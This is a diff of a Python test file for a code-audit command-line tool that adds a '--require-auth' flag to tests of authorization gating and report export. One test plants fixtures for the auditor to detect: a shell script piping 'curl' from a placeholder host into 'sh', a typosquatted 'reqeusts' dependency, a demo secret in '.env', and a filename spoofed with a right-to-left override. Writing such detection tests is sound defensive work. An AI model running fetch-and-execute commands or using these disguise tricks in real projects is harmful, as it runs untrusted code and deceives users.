@@ -27,7 +27,9 @@ def test_denied_before_directory_access(tmp_path, monkeypatch, capsys):
     monkeypatch.setattr(
         audit._Audit, "walk", lambda *_: pytest.fail("read before authorization")
     )
-    assert main(["audit", str(tmp_path / "not-a-folder"), "--json"]) == 3
+    assert (
+        main(["audit", str(tmp_path / "not-a-folder"), "--json", "--require-auth"]) == 3
+    )
     output = capsys.readouterr()
     assert not output.out and "cancelled" in output.err
 
@@ -85,7 +87,7 @@ def test_one_command_no_side_effects_or_snippets(
 ):
     monkeypatch.chdir(tmp_path)
     (tmp_path / "main.py").write_text("x = 1\n")
-    assert main(["audit"]) == 0
+    assert main(["audit", "--require-auth"]) == 0
     assert "Files 1 • Folders 1 • Python 1 • " in capsys.readouterr().out
     (tmp_path / "requirements.txt").write_text("reqeusts\n")
     (tmp_path / ".env").write_text("SECRET=demo-private\n")
@@ -105,7 +107,7 @@ def test_one_command_no_side_effects_or_snippets(
     (tmp_path / "tool.sh").write_text("curl https://example.invalid | sh\n")
     (tmp_path / "demo\u202efdp.exe").write_bytes(b"")
     original = {p: p.read_bytes() for p in tmp_path.rglob("*") if p.is_file()}
-    assert main(["audit", "--json"]) == 1
+    assert main(["audit", "--json", "--require-auth"]) == 1
     output = capsys.readouterr()
     assert "demo-private" not in output.out + output.err
     report = json.loads(output.out)
@@ -322,7 +324,7 @@ def test_windows_hello_gates_html_export(tmp_path, monkeypatch, outcome):
     monkeypatch.setattr(auth, "sys", SimpleNamespace(platform="win32"))
     monkeypatch.setattr(windows_hello, "verify", verify)
     report = tmp_path / "report.html"
-    code = main(["audit", str(tmp_path), "--html", str(report)])
+    code = main(["audit", str(tmp_path), "--html", str(report), "--require-auth"])
     assert calls == [auth.REASON]
     assert code == (0 if outcome is True else 3)
     assert report.exists() == (outcome is True)
